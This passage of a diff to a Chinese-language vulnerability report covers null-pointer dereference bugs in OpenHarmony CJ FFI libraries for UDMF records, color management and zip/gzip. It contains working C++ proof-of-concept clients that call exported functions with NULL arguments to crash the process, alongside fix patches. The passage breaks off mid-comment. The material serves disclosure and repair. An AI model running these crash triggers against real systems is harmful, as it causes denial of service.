-`FfiUDMFUnifiedRecordConstructorwithOnlyType(nullptr)` 经 `FFIData::Create<CUnifiedRecord>(nullptr)` 构造对象；`CUnifiedRecord(const char*)` 检测到 `!type` 后只打日志并提前返回，成员 `unifiedRecord_` 仍是默认构造的空 `std::shared_ptr`，但 `FFIData::Create` 仍视为成功并返回该对象 id（实测 id=1）。随后任何读取该记录状态的调用（`FfiUDMFUnifiedRecordGetType` → `CUnifiedRecord::GetType`，或 `GetValue`）直接解引用 `unifiedRecord_`，在 `unified_record_impl.cpp:245` 触发 SIGSEGV。`FfiUDMFUnifiedRecordConstructorwithType(type, value)` 同类缺少 null 检查。
+FfiUDMFUnifiedRecordConstructorwithOnlyType 调用 FFIData::Create<CUnifiedRecord>(type)；CUnifiedRecord::CUnifiedRecord(const char* type) 在 !type 时仅打印日志并 return，不建立 unifiedRecord_（保持空 shared_ptr）；FFI 仍返回对象 id。之后 FfiUDMFUnifiedRecordGetType(id) → CUnifiedRecord::GetType() 执行 `this->unifiedRecord_->GetType()`（unified_record_impl.cpp:245）解引用空指针 → SIGSEGV。另一入口 FfiUDMFUnifiedRecordConstructorwithType(type, value) 同缺 null 检查（本 PoC 使用 withOnlyType）。
 
-**前置条件（如实说明）**：需直接向 FFI 导出传 `type=NULL`（正常 CJ 运行时传入合法 UTD 类型字符串）；构造成功后返回的是合法 id，后续 GetType 的行为是库自身状态不一致导致。影响限于调用进程，按 CWE-476、Medium 5.5 计。
+**触发条件**：调用 FfiUDMFUnifiedRecordConstructorwithOnlyType(nullptr) 得到 id=1；再调用 FfiUDMFUnifiedRecordGetType(1)。对照：type="general.file" 时 GetType 返回 "general.file"。
 
-**上游状态**：v5.1 仅含 withType 两参入口（同缺 null 校验，空 type 在 `IsValidUtdId(type)` 的 std::string 隐式构造处崩溃）；v6.0/v7.0/master 含 withOnlyType 且 GetType 无判空。2026-12-16 复核 master 770f3433 仍无修复。
+**影响路径**：FfiUDMFUnifiedRecordConstructorwithOnlyType（L41）→ FfiUDMFUnifiedRecordGetType（L59）；实现 CUnifiedRecord 构造与 GetType 在 unified_record_impl.cpp:161,243
 
 ### 3. PoC 源代码
 
 ```c
-/* 真库 dlopen 驱动（cases/udmf_record_null_type/poc.c） */
-int64_t id = ctor_with_type(NULL);   /* FfiUDMFUnifiedRecordConstructorwithOnlyType -> id=1 */
-char *type = FfiUDMFUnifiedRecordGetType(id);  /* unifiedRecord_->GetType() 空指针解引用 */
+/* Real-library client for UDMF CJ FFI null-type record state bug.
+ *
+ * Target: real libcj_unified_data_channel_ffi.z.so
+ *   FfiUDMFUnifiedRecordConstructorwithOnlyType(const char *type) -> id
+ *   FfiUDMFUnifiedRecordGetType(int64_t id) -> char*
+ *
+ * With type == nullptr the constructor logs and returns a valid FFIData id
+ * whose CUnifiedRecord::unifiedRecord_ stays nullptr; GetType() then calls
+ * unifiedRecord_->GetType() without a null check -> SIGSEGV.
+ *
+ *   ./client <lib> control  -> type="general.file", GetType returns string
+ *   ./client <lib> trigger  -> type=nullptr, GetType dereferences null
+ */
+#include <dlfcn.h>
+#include <cstdint>
+#include <cstdio>
+#include <cstring>
+
+using CtorTypeFn = int64_t (*)(const char *);
+using GetTypeFn = char *(*)(int64_t);
+
+int main(int argc, char **argv)
+{
+    if (argc < 3) {
+        fprintf(stderr, "usage: %s <lib> <control|trigger>\n", argv[0]);
+        return 2;
+    }
+    const bool control = (strcmp(argv[2], "control") == 0);
+    void *h = dlopen(argv[1], RTLD_NOW | RTLD_LOCAL);
+    if (h == nullptr) {
+        fprintf(stderr, "[run] dlopen failed: %s\n", dlerror());
+        return 2;
+    }
+    auto ctor = reinterpret_cast<CtorTypeFn>(dlsym(h, "FfiUDMFUnifiedRecordConstructorwithOnlyType"));
+    auto get_type = reinterpret_cast<GetTypeFn>(dlsym(h, "FfiUDMFUnifiedRecordGetType"));
+    if (ctor == nullptr || get_type == nullptr) {
+        fprintf(stderr, "[run] dlsym failed: %s\n", dlerror());
+        return 2;
+    }
+    char type[] = "general.file";
+    int64_t id = ctor(control ? type : nullptr);
+    fprintf(stderr, "[run] %s ConstructorwithOnlyType(%s) -> id=%lld\n",
+        control ? "control" : "trigger", control ? "\"general.file\"" : "NULL",
+        static_cast<long long>(id));
+    if (id < 0) {
+        fprintf(stderr, "[run] constructor failed\n");
+        return 3;
+    }
+    fflush(stderr);
+    char *ret = get_type(id);
+    fprintf(stderr, "[run] FfiUDMFUnifiedRecordGetType returned %p (%s)\n",
+        static_cast<void *>(ret), ret != nullptr ? ret : "null");
+    fflush(stderr);
+    return 0;
+}
+
 ```
 
-完整驱动见 `cases/udmf_record_null_type/poc.c`；脚本 `tools/harness/repro/udmf_record_null_type/run.sh`。
-
-**运行结果（2026-12-16，真库 libcj_unified_data_channel_ffi.z.so）**：
-
-```
-trigger: [run] trigger ConstructorwithOnlyType(NULL) -> id=1
-         (SIGSEGV) trigger_exit=139
-         gdb: pc -> libcj_unified_data_channel_ffi.z.so file offset 0x1b2af
-         llvm-addr2line(lib.unstripped)：CUnifiedRecord::GetType() unified_record_impl.cpp:245
-         栈返回地址 0x24b60 = FfiUDMFUnifiedRecordGetType
-control: [run] control ConstructorwithOnlyType("general.file") -> id=1
-         [run] FfiUDMFUnifiedRecordGetType returned "general.file"，control_exit=0
-```
-
-**层级为「真库」**：直接驱动随树产出的 `out/x86_64_virt/distributeddatamgr/udmf/libcj_unified_data_channel_ffi.z.so`。证据：`tools/harness/repro/udmf_record_null_type/evidence/{trigger,control,gdb_trigger}.log` 与 `symbolize.txt`。
+**PoC 使用方法**：
+['bash tools/harness/repro/udmf_record_null_type/run.sh          # 真库 trigger SIGSEGV exit 139; control exit 0', 'bash tools/harness/repro/udmf_record_null_type/run_gdb.sh      # gdb：libcj_unified_data_channel_ffi 0x1b2af = unified_record_impl.cpp:245']
 
 ### 4. 影响分析
 
-- **影响模块**：`foundation/distributeddatamgr/udmf` 的 `libcj_unified_data_channel_ffi.z.so`。
-- **影响功能**：`FfiUDMFUnifiedRecordConstructorwithOnlyType` / `withType` → `FfiUDMFUnifiedRecordGetType` / `GetValue`。
-- **影响版本**：v6.0 / v7.0 / master（770f3433）含 withOnlyType 且 GetType 无判空 → affected；v5.1 两参 withType 同缺 null type 校验 → affected（同因，入口不同）；v4.1 / v5.0 无 unified_record_ffi.cpp → not_affected。见 `IMPACT_MATRIX.md`。
-- **严重程度**：Medium（5.5）。确定的空指针解引用（真库 SIGSEGV），影响限于调用进程。
+**影响的代码模块**：foundation/distributeddatamgr/udmf
+
+**影响的功能模块**：foundation/distributeddatamgr/udmf · interfaces/cj/src
+
+**影响的 OpenHarmony 版本分支**：
+
+**分支判定（严格口径，仅计 branch_evidence）**
+- v4.1: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
+- v5.0: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
+- v5.1: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v6.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v7.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- master: 🔴 affected（运行实证：验证基线 770f34338d05 上运行复现；证据见第 3 节）
+
+（本案例 6 分支：affected 4 = 运行实证 1 + 符号探测 3；not_affected 2；unknown 0）
+
+**上游版本预测（风险线索，不代替分支证据）**
+- [预测] v4.1: ？ 无上游版本信息，无法预测
+- [预测] v5.0: ？ 无上游版本信息，无法预测
+- [预测] v5.1: ？ 无上游版本信息，无法预测
+- [预测] v6.0: ？ 无上游版本信息，无法预测
+- [预测] v7.0: ？ 无上游版本信息，无法预测
+- [预测] master: ？ 无上游版本信息，无法预测
 
 ### 5. 修复建议
 
-FFI 构造入口对 null type 返回 -1，GetType/GetValue 对 `unifiedRecord_` 判空（补丁 `cases/udmf_record_null_type/patch.diff`，镜像 `patches/udmf_record_null_type.patch`）：
+在 FfiUDMFUnifiedRecordConstructorwithOnlyType / FfiUDMFUnifiedRecordConstructorwithType 入口检查 `if (type == nullptr) return -1;`；并在 CUnifiedRecord::GetType/GetValue 中判 `if (this->unifiedRecord_ == nullptr) return nullptr / CJValueType{};`（构造失败时亦不应建立空状态对象）。补丁见 cases/udmf_record_null_type/patch.diff（镜像 patches/udmf_record_null_type.patch）。
 
-```cpp
-if (type == nullptr) { LOGE("CUnifiedRecord failed, type is null."); return -1; }
-...
-if (this->unifiedRecord_ == nullptr) { return nullptr; }   // GetType（GetValue 返回 CJValueType{}）
+**修复补丁**（`patch.diff`）：
+```diff
+--- a/foundation/distributeddatamgr/udmf/interfaces/cj/src/unified_record_ffi.cpp
++++ b/foundation/distributeddatamgr/udmf/interfaces/cj/src/unified_record_ffi.cpp
+@@ -40,6 +40,10 @@
+ 
+ int64_t FfiUDMFUnifiedRecordConstructorwithOnlyType(const char *type)
+ {
++    if (type == nullptr) {
++        LOGE("CUnifiedRecord failed, type is null.");
++        return -1;
++    }
+     auto nativeCJUnifiedRecord = FFIData::Create<CUnifiedRecord>(type);
+     if (nativeCJUnifiedRecord == nullptr) {
+         return -1;
+@@ -49,6 +53,10 @@
+ 
+ int64_t FfiUDMFUnifiedRecordConstructorwithType(const char *type, CJValueType value)
+ {
++    if (type == nullptr) {
++        LOGE("CUnifiedRecord failed, type is null.");
++        return -1;
++    }
+     auto nativeCJUnifiedRecord = FFIData::Create<CUnifiedRecord>(type, value);
+     if (nativeCJUnifiedRecord == nullptr) {
+         return -1;
+--- a/foundation/distributeddatamgr/udmf/interfaces/cj/src/unified_record_impl.cpp
++++ b/foundation/distributeddatamgr/udmf/interfaces/cj/src/unified_record_impl.cpp
+@@ -242,12 +242,20 @@
+ 
+ char *CUnifiedRecord::GetType()
+ {
++    if (this->unifiedRecord_ == nullptr) {
++        LOGE("GetType failed, unifiedRecord_ is nullptr.");
++        return nullptr;
++    }
+     std::string ret = UtdUtils::GetUtdIdFromUtdEnum(this->unifiedRecord_->GetType());
+     return Utils::MallocCString(ret);
+ }
+ 
+ CJValueType CUnifiedRecord::GetValue()
+ {
++    if (this->unifiedRecord_ == nullptr) {
++        LOGE("GetValue failed, unifiedRecord_ is nullptr.");
++        return CJValueType {};
++    }
+     ValueType value = this->unifiedRecord_->GetValue();
+     CJValueType cjvalue = ValueType2CJValueType(value);
+     return cjvalue;
+
 ```
 
 ---
@@ -6712,88 +10787,198 @@ if (this->unifiedRecord_ == nullptr) { return nullptr; }   // GetType（GetValue
 
 | 项目 | 值 |
 |---|---|
-| 组件 | foundation/graphic/graphic_2d（CJ 颜色管理 FFI 库 libcj_color_manager_ffi.z.so） |
-| 源码文件 | interfaces/kits/cj/color_manager/color_mgr_ffi.cpp；interfaces/kits/cj/color_manager/cj_color_manager.cpp |
-| 关键行号 | `CJ_ColorMgrCreate` L45-58（v7/master L50-53）；`CJ_ColorMgrGetColorSpaceName` L64-74；`CJ_ColorMgrGetWhitePoint` L76-99；`CJ_ColorMgrGetGamma` L101-111（错误分支 `*errCode = ...` L69/L81/L106）；`CjColorManager::create(..., int32_t&)` cj_color_manager.cpp:46-52 |
-| CVE 编号 | （新发现；master edaa315d 仍无修复） |
-| CWE 分类 | CWE-476（空指针解引用） |
-| 严重程度 | Medium（CVSS 3.1 `AV:L/AC:L/PR:L/UI:N/S:U/C:N/I:N/A:H` = 5.5） |
-| 评级依据 | FFI 导出入口未校验 errCode 输出指针为空即传入并按引用/解引用使用；传 errCode=NULL 在 CjColorManager::create（cj_color_manager.cpp:49）/CJ_ColorMgrCreate.cfi（color_mgr_ffi.cpp:53）触发空地址读写 SIGSEGV（run_exit=139），影响限调用进程 |
+| 组件 | foundation/graphic/graphic_2d |
+| 源码文件 | foundation/graphic/graphic_2d/interfaces/kits/cj/color_manager/color_mgr_ffi.cpp:45-58（CJ_ColorMgrCreate：传入 errCode 并解引用 *errCode 无判空） |
+| 关键行号 | [45, 111] |
+| CVE 编号 | （新发现） |
+| CWE 分类 | CWE-476 |
 
-```cpp
-// color_mgr_ffi.cpp（本地修复前形态）
+> 源码片段（`foundation/graphic/graphic_2d/interfaces/kits/cj/color_manager/color_mgr_ffi.cpp:45-58（CJ_ColorMgrCreate：传入 errCode 并解引用 *errCode 无判空）` 关键行号 [45, 111]，摘自案例目录 `source_snippet.txt`）：
+
+```c
+        ret.data = ::Utils::MallocCString("Inner error.");
+        return ret;
+    }
+    CMLOGI("[ColorMgr] CJ_ColorMgrCreateByColorSpace success");
+    *id = native->GetID();
+    return ret;
+}
+
 int64_t CJ_ColorMgrCreate(ColorSpacePrimaries primaries, float gamma, int32_t* errCode)
 {
-    std::shared_ptr<ColorSpace> ptr = CjColorManager::create(primaries, gamma, *errCode); // L50 解引用
-    if (*errCode != OK || ptr == nullptr) {                                             // L52
+    CMLOGI("[ColorMgr] CJ_ColorMgrCreate start");
+    std::shared_ptr<ColorSpace> ptr = CjColorManager::create(primaries, gamma, *errCode);
+    if (*errCode != OK || ptr == nullptr) {
         return 0;
     }
-...
-float CJ_ColorMgrGetGamma(int64_t id, int32_t* errCode)
-{
-    auto native = FFIData::GetData<CjColorManager>(id);
+    auto native = FFIData::Create<CjColorManager>(ptr);
     if (native == nullptr) {
-        *errCode = static_cast<int32_t>(CJ_TO_ERROR_CODE_MAP.at(CMError::CM_ERROR_INVALID_ENUM_USAGE)); // L106
         return 0;
     }
+    CMLOGI("[ColorMgr] CJ_ColorMgrCreate success");
+    return native->GetID();
+}
+
 ```
 
 ### 2. 漏洞详细描述
 
-`CJ_ColorMgrCreate` 把调用方传入的 `errCode` 指针直接交给 `CjColorManager::create(primaries, gamma, *errCode)` 并在返回后继续解引用 `*errCode`，全过程没有 `errCode == nullptr` 判断；传 `errCode=NULL` 时在 `cj_color_manager.cpp:49` 发生空地址访问（v5.0-v6.0 则在其后 `if (*errCode != OK...)` 处崩溃，同一缺失校验）。同文件三个 getter 在 `native == nullptr` 错误分支亦直接写 `*errCode`；2026-12-16 额外实测 `CJ_ColorMgrGetGamma(0, nullptr)` 在 `color_mgr_ffi.cpp:106` SIGSEGV。`ColorSpacePrimaries` 为 8 个 float 的平面色度坐标，`CJ_ColorMgrCreate` 接受合法 primaries 与 gamma 后即进入上述路径。
+CJ_ColorMgrCreate 把 errCode 直接传给 CjColorManager::create 并在其后执行 `if (*errCode != OK || ptr == nullptr)`（v5.0-v6.0 源码 L45-56；v7.0/master L50-53 `create(primaries, gamma, *errCode)` 提前解引用），全程不检查 errCode 是否为空；errCode=NULL 时在 cj_color_manager.cpp:49 触发空指针读写。CJ_ColorMgrGetColorSpaceName/GetWhitePoint/GetGamma 在 v7.0/master 的 `native == nullptr` 错误分支亦执行 `*errCode = ...`（L69/L81/L106），同样未判空（2026-12-16 额外以 CJ_ColorMgrGetGamma(0, NULL) 实测 SIGSEGV，location color_mgr_ffi.cpp:106）。
 
-**前置条件（如实说明）**：正常 CJ 运行时传入栈上 errCode 变量地址；本条为 FFI 导出边界对输出指针缺少判空的 CWE-476（与 udmf/ipc 等 FFI 空指针族同类），需直接调用导出符号并传 `errCode=NULL`。影响限于调用进程，按 Medium 5.5 计。
+**触发条件**：调用 CJ_ColorMgrCreate(primaries={0.64,0.33,0.30,0.60,0.15,0.06,0.3127,0.3290}, gamma=2.2, errCode=nullptr)。对照：errCode 指向有效 int32 时返回 id=1、err=0。
 
-**上游状态**：v5.0/v5.1/v6.0 同一文件（3325B）已有 `CJ_ColorMgrCreate` 的无判空解引用；v7.0/master（3908B）进一步在 getter 错误分支直接写 `*errCode`。2026-12-16 复核 master edaa315d 仍无判空修复。
+**影响路径**：CJ_ColorMgrCreate（L45）/ CJ_ColorMgrGetColorSpaceName（L64）/ CJ_ColorMgrGetWhitePoint（L76）/ CJ_ColorMgrGetGamma（L101）（CJ_EXPORT，libcj_color_manager_ffi.z.so 导出）
 
 ### 3. PoC 源代码
 
 ```c
-/* 真库 dlopen 驱动（cases/color_cj_null_errptr/poc.c） */
-ColorSpacePrimaries p = { 0.64f, 0.33f, 0.30f, 0.60f, 0.15f, 0.06f, 0.3127f, 0.3290f };
-CJ_ColorMgrCreate(p, 2.2f, NULL);   /* cj_color_manager.cpp:49 / color_mgr_ffi.cpp:53 SEGV */
+/* Real-library client for color_manager CJ FFI null out-pointer deref.
+ *
+ * Target: real libcj_color_manager_ffi.z.so
+ *   CJ_ColorMgrGetGamma(int64_t id, int32_t* errCode)
+ *   CJ_ColorMgrGetColorSpaceName(int64_t id, int32_t* errCode)
+ *
+ * Exported functions dereference errCode without a null check, including on
+ * the invalid-id error path (`*errCode = ...`).  Passing errCode=nullptr with
+ * id=0 writes to address 0 -> SIGSEGV.
+ *
+ *   ./client <lib> control  -> errCode valid, id=0, returns normally
+ *   ./client <lib> trigger  -> errCode=nullptr, id=0
+ */
+#include <dlfcn.h>
+#include <cstdint>
+#include <cstdio>
+#include <cstring>
+
+struct ColorSpacePrimaries {
+    float rX;
+    float rY;
+    float gX;
+    float gY;
+    float bX;
+    float bY;
+    float wX;
+    float wY;
+};
+
+using CreateFn = int64_t (*)(ColorSpacePrimaries, float, int32_t *);
+
+int main(int argc, char **argv)
+{
+    if (argc < 3) {
+        fprintf(stderr, "usage: %s <lib> <control|trigger>\n", argv[0]);
+        return 2;
+    }
+    const bool control = (strcmp(argv[2], "control") == 0);
+    void *h = dlopen(argv[1], RTLD_NOW | RTLD_LOCAL);
+    if (h == nullptr) {
+        fprintf(stderr, "[run] dlopen failed: %s\n", dlerror());
+        return 2;
+    }
+    auto create = reinterpret_cast<CreateFn>(dlsym(h, "CJ_ColorMgrCreate"));
+    if (create == nullptr) {
+        fprintf(stderr, "[run] dlsym failed: %s\n", dlerror());
+        return 2;
+    }
+    int32_t err = -1;
+    int32_t *errPtr = control ? &err : nullptr;
+    ColorSpacePrimaries primaries = { 0.64f, 0.33f, 0.30f, 0.60f, 0.15f, 0.06f, 0.3127f, 0.3290f };
+    fprintf(stderr, "[run] %s CJ_ColorMgrCreate(errCode=%p)\n",
+        control ? "control" : "trigger", static_cast<void *>(errPtr));
+    fflush(stderr);
+    int64_t id = create(primaries, 2.2f, errPtr);
+    fprintf(stderr, "[run] returned id=%lld err=%d\n", static_cast<long long>(id), err);
+    fflush(stderr);
+    return 0;
+}
+
 ```
 
-完整驱动见 `cases/color_cj_null_errptr/poc.c`；脚本 `tools/harness/repro/color_cj_null_errptr/run.sh`。
-
-**运行结果（2026-12-16，真库 libcj_color_manager_ffi.z.so）**：
-
-```
-trigger: [run] trigger CJ_ColorMgrCreate(errCode=0)
-         (SIGSEGV) trigger_exit=139
-         gdb: pc -> libcj_color_manager_ffi.z.so file offset 0x5085
-         llvm-addr2line(lib.unstripped)：CjColorManager::create(...) cj_color_manager.cpp:49
-         调用帧 CJ_ColorMgrCreate.cfi color_mgr_ffi.cpp:53
-control: [run] control CJ_ColorMgrCreate(errCode=0x...)
-         [run] returned id=1 err=0，control_exit=0
-```
-
-**层级为「真库」**：直接驱动随树产出的 `out/x86_64_virt/graphic/graphic_2d/libcj_color_manager_ffi.z.so`，客户端仅用树内 clang + musl sysroot 编译。证据：`tools/harness/repro/color_cj_null_errptr/evidence/{trigger,control,gdb_trigger}.log` 与 `symbolize.txt`。
+**PoC 使用方法**：
+['bash tools/harness/repro/color_cj_null_errptr/run.sh          # 真库 trigger SIGSEGV exit 139; control exit 0', 'bash tools/harness/repro/color_cj_null_errptr/run_gdb.sh      # gdb：libcj_color_manager_ffi 0x5085 = cj_color_manager.cpp:49']
 
 ### 4. 影响分析
 
-- **影响模块**：`foundation/graphic/graphic_2d` 的 `libcj_color_manager_ffi.z.so`（CJ 色彩管理 FFI）。
-- **影响功能**：`CJ_ColorMgrCreate` 及 `CJ_ColorMgrGetColorSpaceName` / `GetWhitePoint` / `GetGamma` 的 errCode 读写路径。
-- **影响版本**：v5.0 / v5.1 / v6.0（3325B，Create 路径无判空）、v7.0（4694cb8d）与 master（edaa315d）均受影响 → affected；v4.1 无 color_mgr_ffi.cpp → not_affected。见 `IMPACT_MATRIX.md`。
-- **严重程度**：Medium（5.5）。确定的空指针读写（真库 SIGSEGV），影响限于调用进程。
+**影响的代码模块**：foundation/graphic/graphic_2d
+
+**影响的功能模块**：foundation/graphic/graphic_2d · interfaces/kits/cj/color_manager
+
+**影响的 OpenHarmony 版本分支**：
+
+**分支判定（严格口径，仅计 branch_evidence）**
+- v4.1: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
+- v5.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v5.1: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v6.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v7.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- master: 🔴 affected（运行实证：验证基线 edaa315dc511 上运行复现；证据见第 3 节）
+
+（本案例 6 分支：affected 5 = 运行实证 1 + 符号探测 4；not_affected 1；unknown 0）
+
+**上游版本预测（风险线索，不代替分支证据）**
+- [预测] v4.1: ？ 无上游版本信息，无法预测
+- [预测] v5.0: ？ 无上游版本信息，无法预测
+- [预测] v5.1: ？ 无上游版本信息，无法预测
+- [预测] v6.0: ？ 无上游版本信息，无法预测
+- [预测] v7.0: ？ 无上游版本信息，无法预测
+- [预测] master: ？ 无上游版本信息，无法预测
 
 ### 5. 修复建议
 
-在各入口首行判空 errCode（GetWhitePoint 返回 nullptr，其余返回 0；补丁 `cases/color_cj_null_errptr/patch.diff`，镜像 `patches/color_cj_null_errptr.patch`）：
+在 CJ_ColorMgrCreate / CJ_ColorMgrGetColorSpaceName / CJ_ColorMgrGetWhitePoint / CJ_ColorMgrGetGamma 入口检查 `if (errCode == nullptr) return 0;`（GetWhitePoint 返回 nullptr）；CJ_ColorMgrCreate 再调用 create；CJ_ColorMgrCreateByColorSpace 对 id 同理判空。补丁见 cases/color_cj_null_errptr/patch.diff（镜像 patches/color_cj_null_errptr.patch）。
 
-```cpp
-if (errCode == nullptr) {
-    CMLOGE("[ColorMgr] CJ_ColorMgrCreate errCode is nullptr");
-    return 0;
-}
+**修复补丁**（`patch.diff`）：
+```diff
+--- a/foundation/graphic/graphic_2d/interfaces/kits/cj/color_manager/color_mgr_ffi.cpp
++++ b/foundation/graphic/graphic_2d/interfaces/kits/cj/color_manager/color_mgr_ffi.cpp
+@@ -48,6 +48,10 @@
+ 
+ int64_t CJ_ColorMgrCreate(ColorSpacePrimaries primaries, float gamma, int32_t* errCode)
+ {
++    if (errCode == nullptr) {
++        CMLOGE("[ColorMgr] CJ_ColorMgrCreate errCode is nullptr");
++        return 0;
++    }
+     CMLOGI("[ColorMgr] CJ_ColorMgrCreate start");
+     std::shared_ptr<ColorSpace> ptr = CjColorManager::create(primaries, gamma, *errCode);
+     if (*errCode != OK || ptr == nullptr) {
+@@ -63,6 +67,10 @@
+ 
+ uint32_t CJ_ColorMgrGetColorSpaceName(int64_t id, int32_t* errCode)
+ {
++    if (errCode == nullptr) {
++        CMLOGE("[ColorMgr] CJ_ColorMgrGetColorSpaceName errCode is nullptr");
++        return 0;
++    }
+     CMLOGI("[ColorMgr] CJ_ColorMgrGetColorSpaceName start");
+     auto native = FFIData::GetData<CjColorManager>(id);
+     if (native == nullptr) {
+@@ -75,6 +83,10 @@
+ 
+ float* CJ_ColorMgrGetWhitePoint(int64_t id, int32_t* errCode)
+ {
++    if (errCode == nullptr) {
++        CMLOGE("[ColorMgr] CJ_ColorMgrGetWhitePoint errCode is nullptr");
++        return nullptr;
++    }
+     CMLOGI("[ColorMgr] CJ_ColorMgrGetWhitePoint start");
+     auto native = FFIData::GetData<CjColorManager>(id);
+     if (native == nullptr) {
+@@ -100,6 +112,10 @@
+ 
+ float CJ_ColorMgrGetGamma(int64_t id, int32_t* errCode)
+ {
++    if (errCode == nullptr) {
++        CMLOGE("[ColorMgr] CJ_ColorMgrGetGamma errCode is nullptr");
++        return 0;
++    }
+     CMLOGI("[ColorMgr] CJ_ColorMgrGetGamma start");
+     auto native = FFIData::GetData<CjColorManager>(id);
+     if (native == nullptr) {
+
 ```
 
-同时建议对 `CJ_ColorMgrCreateByColorSpace` 的 `int64_t* id` 做同类判空。
-
 ---
-
----
-
 
 ## bundle-cj-zip-null-errptr
 
@@ -6801,77 +10986,404 @@ if (errCode == nullptr) {
 
 | 项目 | 值 |
 |---|---|
-| 组件 | foundation/bundlemanager/bundle_framework（CJ Bundle FFI 库 libcj_bundle_manager_ffi.z.so） |
-| 源码文件 | interfaces/kits/cj/src/zip_ffi.cpp；gzip_ffi.cpp；checksum_ffi.cpp |
-| 关键行号 | `FfiBundleManagerZipCompress` zip_ffi.cpp:408-418（L410 `*errCode = 0;`）；zip_ffi.cpp 共 13 处（L410/423/436/448/460/473/485/497/509/521/533/545/581）；gzip_ffi.cpp 8 处（L145/158/171/183/195/207/219/231）；checksum_ffi.cpp 1 处（L49） |
-| CVE 编号 | （新发现；master 907747dd 仍无修复） |
-| CWE 分类 | CWE-476（空指针解引用） |
-| 严重程度 | Medium（CVSS 3.1 `AV:L/AC:L/PR:L/UI:N/S:U/C:N/I:N/A:H` = 5.5） |
-| 评级依据 | 22 个 CJ FFI 导出入口在参数校验前无条件写 `*errCode = 0;`；errCode 为可空输出指针，传 NULL 于 zip_ffi.cpp:410 写空地址 SIGSEGV（真库 run_exit=139），影响限调用进程 |
+| 组件 | foundation/bundlemanager/bundle_framework |
+| 源码文件 | foundation/bundlemanager/bundle_framework/interfaces/kits/cj/src/zip_ffi.cpp:408-418（FfiBundleManagerZipCompress：L410 `*errCode = 0;` 先于 L411 参数校验） |
+| 关键行号 | [408, 594] |
+| CVE 编号 | （新发现） |
+| CWE 分类 | CWE-476 |
 
-```cpp
-// zip_ffi.cpp（本地修复前形态）
+> 源码片段（`foundation/bundlemanager/bundle_framework/interfaces/kits/cj/src/zip_ffi.cpp:408-418（FfiBundleManagerZipCompress：L410 `*errCode = 0;` 先于 L411 参数校验）` 关键行号 [408, 594]，摘自案例目录 `source_snippet.txt`）：
+
+```c
+{
+    delete static_cast<CjZipEntity*>(ffiInst);
+}
+
 FFI_EXPORT void FfiBundleManagerZipCompress(void* ffiInst, ZipCompressParam* param, int32_t* errCode)
 {
-    *errCode = 0;                                  // L410 未判 errCode 即解引用
+    *errCode = 0;
     if (ffiInst == nullptr || param == nullptr) {
         *errCode = ERR_ZLIB_INTERNAL_STRUCT_ERROR;
         APP_LOGE("FfiBundleManagerZipCompress param check failed");
         return;
     }
-    ...
+    auto entity = static_cast<CjZipEntity*>(ffiInst);
+    *errCode = entity->Compress(param);
+    return;
 }
+
+FFI_EXPORT void FfiBundleManagerZipCompress2(void* ffiInst, ZipCompressParam* param, int32_t* errCode)
+{
+
 ```
 
 ### 2. 漏洞详细描述
 
-`zip_ffi.cpp` / `gzip_ffi.cpp` / `checksum_ffi.cpp` 的 22 个导出入口统一把 `int32_t* errCode` 当作调用方提供的输出指针，但首条语句即是 `*errCode = 0;`，随后才检查 `ffiInst`、`param`、`mode` 等参数。全部入口均未判断 `errCode == nullptr`，因此传入空输出指针即在函数序言写地址 0，属于确定的空指针写。代表性入口 `FfiBundleManagerZipCompress`（L408）在 L410 执行 `*errCode = 0;`；同族包括 Zip* 13 个、GZip* 8 个、ChecksumCrc32 1 个。
+zip_ffi.cpp:410 `FfiBundleManagerZipCompress` 在检查 ffiInst/param 之前执行 `*errCode = 0;`，errCode 本身未判空；同文件 FfiBundleManagerZipCompress2/CompressBound/Deflate/DeflateEnd/DeflateInit2/GetZStream/Inflate/InflateEnd/InflateInit/InflateInit2/UnCompress/GetOriginalSize，以及 gzip_ffi.cpp:145-231 的 8 个 GZip 入口、checksum_ffi.cpp:49 的 ChecksumCrc32 全部同形（`*errCode = 0;` 为函数首条语句或首条可执行语句之一）。传 errCode=NULL 即空指针写。上游 6.0/7.0/master 仍同形无修复。
 
-**前置条件（如实说明）**：正常 CJ 运行时传入栈上 errCode 变量地址；本条为 FFI 导出边界对输出指针缺少判空的 CWE-476（与 color_cj_null_errptr / udmf 等 FFI 空指针族同类），需直接调用导出符号并传 `errCode=NULL`。`ZipInstCreate` 不依赖服务端，可纯本地复现。影响限于调用进程，按 Medium 5.5 计。
+**触发条件**：先调用 FfiBundleManagerZipInstCreate() 取得合法实例；再调用 FfiBundleManagerZipCompress(inst, &ZipCompressParam{destBuf,destBufLen=128,srcBuf,srcBufLen=14,level=6}, nullptr)。对照：errCode 指向有效 int32 时返回 err=0、outStatus=0、outDestLen=22。
 
-**上游状态**：v6.0/v7.0/master 三个文件中 `*errCode = 0;` 仍位于参数校验之前（22 处），2026-12-16 复核 gitcode master 907747dd 仍无判空修复；v4.1 无 CJ 目录、v5.0 无这三个文件、v5.1 zip_ffi.cpp 为无 errCode 的旧 API，均不受影响。
+**影响路径**：FfiBundleManagerZipCompress（zip_ffi.cpp:408）；同族含 zip_ffi.cpp 13 个、gzip_ffi.cpp 8 个、checksum_ffi.cpp 1 个导出入口（共 22 个）
 
 ### 3. PoC 源代码
 
 ```c
-/* 真库 dlopen 驱动（cases/bundle_cj_zip_null_errptr/poc.c） */
-void *inst = FfiBundleManagerZipInstCreate();
-ZipCompressParam param = { dest, 128, src, 14, -1, -1, 6 };
-FfiBundleManagerZipCompress(inst, &param, NULL);   /* zip_ffi.cpp:410 SEGV */
+/* Real-library client for bundle_framework CJ zip FFI null errCode deref.
+ *
+ * Target: real libcj_bundle_manager_ffi.z.so
+ *   FfiBundleManagerZipCompress(void* ffiInst, ZipCompressParam* param, int32_t* errCode)
+ *   FfiBundleManagerGetOriginalSize(const char* path, int32_t* errCode)
+ *
+ * Every exported zip/gzip/checksum FFI entry stores `*errCode = 0` before
